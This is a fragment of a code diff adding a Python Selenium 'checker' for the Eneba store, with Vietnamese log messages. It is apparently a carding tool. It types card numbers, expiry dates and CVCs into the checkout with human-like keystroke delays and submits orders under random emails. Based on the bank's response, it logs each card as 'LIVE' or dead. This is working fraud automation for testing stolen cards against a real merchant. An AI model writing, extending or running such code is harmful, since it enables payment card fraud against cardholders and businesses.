+            driver.switch_to.default_content()
+            self.log("[INFO] Đã nhập Card Number!")
+            time.sleep(2)
+        except Exception as e:
+            self.log(f"[ERROR] Không nhập được card number: {e}")
+            return False
+        try:
+            wait.until(EC.frame_to_be_available_and_switch_to_it((By.ID, "expiryDate")))
+            exp_input = wait.until(EC.visibility_of_element_located((By.CSS_SELECTOR, "input[name='exp-date'],input#checkout-frames-expiry-date")))
+            exp_input.clear()
+            for ch in expiry:
+                exp_input.send_keys(ch)
+                time.sleep(random.uniform(0.05, 0.08))
+            driver.switch_to.default_content()
+            self.log("[INFO] Đã nhập Expiry!")
+            time.sleep(2)
+        except Exception as e:
+            self.log(f"[ERROR] Không nhập được expiry date: {e}")
+            return False
+        try:
+            wait.until(EC.frame_to_be_available_and_switch_to_it((By.ID, "cvv")))
+            cvc_input = wait.until(EC.visibility_of_element_located((By.CSS_SELECTOR, "input[name='cvc'],input#checkout-frames-cvv")))
+            cvc_input.clear()
+            for ch in cvc:
+                cvc_input.send_keys(ch)
+                time.sleep(random.uniform(0.07, 0.12))
+            driver.switch_to.default_content()
+            self.log("[INFO] Đã nhập CVC!")
+            time.sleep(2)
+        except Exception as e:
+            self.log(f"[ERROR] Không nhập được CVC: {e}")
+            return False
+        try:
+            holder_input = wait.until(EC.visibility_of_element_located((By.CSS_SELECTOR, "input#cardHolder,input[name='cardHolder']")))
+            holder_input.clear()
+            holder_input.send_keys(holder)
+            self.log(f"[INFO] Đã nhập Holder: {holder}")
+            time.sleep(2)
+        except Exception as e:
+            self.log(f"[ERROR] Không nhập được Holder: {e}")
+            return False
+        try:
+            wait.until(EC.visibility_of_element_located((By.XPATH, "//button[contains(@class,'pr0yIU') and @type='submit' and span[text()='Continue']]")))
+            time.sleep(2)
+            continue_btn = driver.find_element(By.XPATH, "//button[contains(@class,'pr0yIU') and @type='submit' and span[text()='Continue']]")
+            driver.execute_script("arguments[0].scrollIntoView({behavior:'smooth'});", continue_btn)
+            time.sleep(1)
+            try:
+                continue_btn.click()
+            except Exception:
+                driver.execute_script("arguments[0].click();", continue_btn)
+            time.sleep(2)
+            self.log("[INFO] Đã bấm Continue sau khi nhập thẻ!")
+        except Exception as e:
+            self.log(f"[ERROR] Không bấm được Continue sau khi nhập thẻ: {e}")
+            return False
+        try:
+            wait.until(EC.visibility_of_element_located((By.CSS_SELECTOR, ".ReactModal__Overlay")))
+            time.sleep(1.5)
+            overlay = driver.find_element(By.CSS_SELECTOR, ".ReactModal__Overlay")
+            email_input = overlay.find_element(By.CSS_SELECTOR, "input[type='email']#email")
+            email_val = random_email()
+            email_input.clear()
+            email_input.send_keys(email_val)
+            self.log(f"[INFO] Đã nhập Email vào overlay: {email_val}")
+            time.sleep(1.2)
+            cont2_btn = overlay.find_element(By.XPATH, ".//button[contains(@class,'pr0yIU') and @type='submit' and span[text()='Continue']]")
+            driver.execute_script("arguments[0].scrollIntoView(true);", cont2_btn)
+            time.sleep(1)
+            try:
+                cont2_btn.click()
+            except Exception:
+                driver.execute_script("arguments[0].click();", cont2_btn)
+            self.log("[INFO] Đã bấm Continue trong overlay!")
+            time.sleep(2)
+        except Exception as e:
+            self.log(f"[ERROR] Không thao tác được với overlay nhập email: {e}")
+            return False
+
+        # === CHECK RESULT ===
+        try:
+            WebDriverWait(driver, 90).until(
+                EC.visibility_of_element_located((By.XPATH, "//h1[contains(translate(text(),'ABCDEFGHIJKLMNOPQRSTUVWXYZ','abcdefghijklmnopqrstuvwxyz'),'thank you for your order')]"))
+            )
+            self.log("[ORDER] ĐÃ THẤY THANK YOU FOR YOUR ORDER!")
+            self.live_log(f"{card_raw} - LIVE!")
+            return True
+        except Exception as e:
+            html = driver.page_source
+            if 'Transaction failed due to a technical problem' in html:
+                self.log(f"[ORDER] Transaction failed - technical problem!")
+                self.die_log(f"{card_raw} - Transaction failed - technical problem!")
+                return False
+            if '<h1>Product Reservation Failed</h1>' in html:
+                self.log(f"[ORDER] Product Reservation Failed!")
+                self.die_log(f"{card_raw} - Product Reservation Failed!")
+                return False
+            if 'The bank has blocked the transaction for security reasons' in html:
+                self.log(f"[ORDER] Bank blocked transaction!")
+                self.die_log(f"{card_raw} - Bank blocked transaction!")
+                return False
+            if 'One or more credit card details are incorrect or missing' in html:
+                self.log(f"[ORDER] CVC Incorrect!")
+                self.die_log(f"{card_raw} - CVC Incorrect!")
+                return False
+            if '3DS authentication failed because the confirmation code was entered incorrectly' in html:
+                self.log(f"[ORDER] 3DS authentication failed!")
+                self.die_log(f"{card_raw} - 3DS authentication failed!")
+                return False
+            if '<h1>Transaction declined due to security concerns</h1>' in html:
+                self.log(f"[ORDER] Transaction declined due to security concerns!")
+                self.die_log(f"{card_raw} - Transaction declined security!")
+                return False
+            if 'The transaction failed, no funds were debited' in html:
+                self.log(f"[ORDER] Transaction failed, no funds were debited!")
+                self.die_log(f"{card_raw} - Transaction failed!")
+                return False
+            if 'Insufficient funds' in html:
+                self.log(f"[ORDER] Insufficient funds!")
+                self.die_log(f"{card_raw} - Insufficient funds!")
+                return False
+            if '<h1>Transaction rejected</h1>' in html:
+                self.log(f"[ORDER] Transaction Rejected - RISK - WORK!")
+                self.die_log(f"{card_raw} - Transaction Rejected - RISK - WORK!")
+                return False
+            if 'It seems you have requested the cancellation of a transaction or subscription' in html:
+                self.log(f"[ORDER] Cancellation of a transaction!")
+                self.die_log(f"{card_raw} - Cancellation of a transaction!")
+                return False
+                
+            self.log("[ORDER] KHÔNG thấy Thank you, fail.")
+            self.die_log(f"{card_raw} - Fail!")
+            return False
+
+    def run(self):
+        self.root.mainloop()
+
+if __name__ == "__main__":
+    EnebaSeleniumChecker().run()
